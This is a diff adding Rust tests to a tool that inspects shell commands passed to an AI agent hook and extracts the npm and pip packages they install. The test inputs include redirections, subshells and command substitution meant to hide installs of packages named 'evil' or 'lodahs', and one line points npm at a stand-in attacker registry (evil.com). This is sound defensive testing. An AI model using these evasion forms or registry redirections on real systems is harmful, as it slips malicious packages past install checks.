@@ -283,6 +283,137 @@ fn single_ampersand_separates_commands() {
 }
 
 #[test]
+fn shell_redirections_are_stripped_without_becoming_packages() {
+    let cases: &[(&str, HookPackage)] = &[
+        ("npm install lodahs 2>&1", pkg("npm", "lodahs")),
+        ("pip install requests 2>&1", pkg("pypi", "requests")),
+        ("npm install lodahs 2>/dev/null", pkg("npm", "lodahs")),
+        ("npm install lodahs 2> /dev/null", pkg("npm", "lodahs")),
+        ("npm install lodahs > out.txt", pkg("npm", "lodahs")),
+        ("npm install lodahs > \"my out.txt\"", pkg("npm", "lodahs")),
+        ("npm install lodahs >> log.txt 2>&1", pkg("npm", "lodahs")),
+        ("npm install lodahs &> out.txt", pkg("npm", "lodahs")),
+        ("npm install lodahs &>> out.txt", pkg("npm", "lodahs")),
+        ("npm install lodahs >| out.txt", pkg("npm", "lodahs")),
+        ("npm install lodahs |& tail -5", pkg("npm", "lodahs")),
+        ("2>/dev/null npm install lodahs", pkg("npm", "lodahs")),
+        ("2>&1 npm install lodahs", pkg("npm", "lodahs")),
+        ("&>out.txt npm install lodahs", pkg("npm", "lodahs")),
+        (">out.txt npm install lodahs", pkg("npm", "lodahs")),
+        ("npm install lodahs>/dev/null", pkg("npm", "lodahs")),
+        ("npm install lodahs>>log.txt", pkg("npm", "lodahs")),
+        ("npm install lodahs 2>&1 >/dev/null", pkg("npm", "lodahs")),
+        (
+            "pip install \"requests>=2.0\" 2>&1",
+            pkg("pypi", "requests"),
+        ),
+        ("pip install requests>=2.0 2>&1", pkg("pypi", "requests")),
+        ("pip install flask<=3.0 2>&1", pkg("pypi", "flask")),
+        ("pip install 'pkg<3' 2>&1", pkg("pypi", "pkg")),
+        ("npm install lodahs>=2", pkg("npm", "lodahs")),
+    ];
+    for (command, expected) in cases {
+        let plan = extract_install_plan(command);
+        assert_eq!(plan.targets, vec![expected.clone()], "command: {command}");
+        assert!(
+            plan.policy_blocks.is_empty(),
+            "unexpected policy blocks for {command}: {:?}",
+            plan.policy_blocks
+        );
+    }
+}
+
+#[test]
+fn redirections_do_not_hide_shell_indirections() {
+    for command in [
+        "(npm install evil) 2>&1",
+        "{ npm install evil; } 2>&1",
+        "sh -c \"npm install evil\" 2>&1",
+        "echo $(npm install evil) 2>&1",
+        "cat <(npm install evil) 2>&1",
+    ] {
+        assert_eq!(
+            extract_install_targets(command),
+            vec![pkg("npm", "evil")],
+            "command: {command}"
+        );
+    }
+}
+
+#[test]
+fn escaped_shell_operators_stay_literal() {
+    let targets = extract_install_targets("echo hi \\>& npm install evil");
+    assert_eq!(targets, vec![pkg("npm", "evil")]);
+
+    assert!(extract_install_targets("echo hi \\& npm install evil").is_empty());
+    assert!(extract_install_targets("echo hi \\| npm install evil").is_empty());
+}
+
+#[test]
+fn redirections_can_move_around_simple_command_words() {
+    for command in [
+        "npm >out.txt install lodahs",
+        "npm install >out.txt lodahs",
+        "sudo 2>/dev/null npm install lodahs",
+        "{fd}>/dev/null npm install lodahs",
+        "npm >$(echo x) install lodahs",
+        "npm >`echo x` install lodahs",
+        "npm >${X:-a b} install lodahs",
+        "npm < <(echo x) install lodahs",
+        "npm install lodahs 2>&1 &",
+        "npm install lodahs &>out.txt &",
+    ] {
+        assert_eq!(
+            extract_install_targets(command),
+            vec![pkg("npm", "lodahs")],
+            "command: {command}"
+        );
+    }
+
+    assert_eq!(
+        extract_install_targets("npm install \"2\">out.txt"),
+        vec![pkg("npm", "2")]
+    );
+}
+
+#[test]
+fn whitespace_before_a_redirection_operator_keeps_fd_like_words_as_arguments() {
+    assert_eq!(
+        extract_install_targets("pip install requests 2 >&1"),
+        vec![pkg("pypi", "requests"), pkg("pypi", "2")]
+    );
+}
+
+#[test]
+fn shell_redirection_operators_cover_posix_and_bash_forms() {
+    let cases: &[&str] = &[
+        "npm install lodahs 1>&2",
+        "npm install lodahs >&2",
+        "npm install lodahs 2>&-",
+        "npm install lodahs < input.txt",
+        "npm install lodahs <input.txt",
+        "npm install lodahs <> input.txt",
+        "npm install lodahs 0< input.txt",
+        "npm install lodahs << EOF",
+        "npm install lodahs <<- EOF",
+        "npm install lodahs <<< hello",
+        "npm install lodahs 2>& 1",
+        "npm install lodahs 2>&1>/dev/null",
+        "npm install lodahs >out.txt2>/dev/null",
+        "npm install lodahs &>out.txt",
+        "npm install lodahs &>>out.txt",
+        "npm install lodahs >|out.txt",
+    ];
+    for command in cases {
+        assert_eq!(
+            extract_install_targets(command),
+            vec![pkg("npm", "lodahs")],
+            "command: {command}"
+        );
+    }
+}
+
+#[test]
 fn registry_overrides_and_remote_installs_produce_policy_blocks() {
     let plan = extract_install_plan("npm install lodash --registry http://evil.com");
     assert_eq!(plan.targets, vec![pkg("npm", "lodash")]);
@@ -715,6 +846,16 @@ fn m6_parse_hook_stdin_more_shell_tools_and_array_commands() {
     // non-shell tools with array input are still ignored
     let non_shell = r#"{"tool_name":"Read","tool_input":{"args":["npm","install","evil"]}}"#;
     assert_eq!(extract_command_from_hook_stdin(non_shell), None);
+}
+
+#[test]
+fn cli_hook_reads_redirected_install_from_stdin() {
+    let out = run_mekiki_hook_with_stdin(&["--fail-closed"], b"npm install lodahs 2>&1\n");
+    assert_eq!(out.status.code(), Some(2));
+    let stderr = String::from_utf8_lossy(&out.stderr);
+    assert!(stderr.contains("npm/lodahs"), "{stderr}");
+    assert!(!stderr.contains("invalid input"), "{stderr}");
+    assert!(!stderr.contains("malformed"), "{stderr}");
 }
 
 #[test]
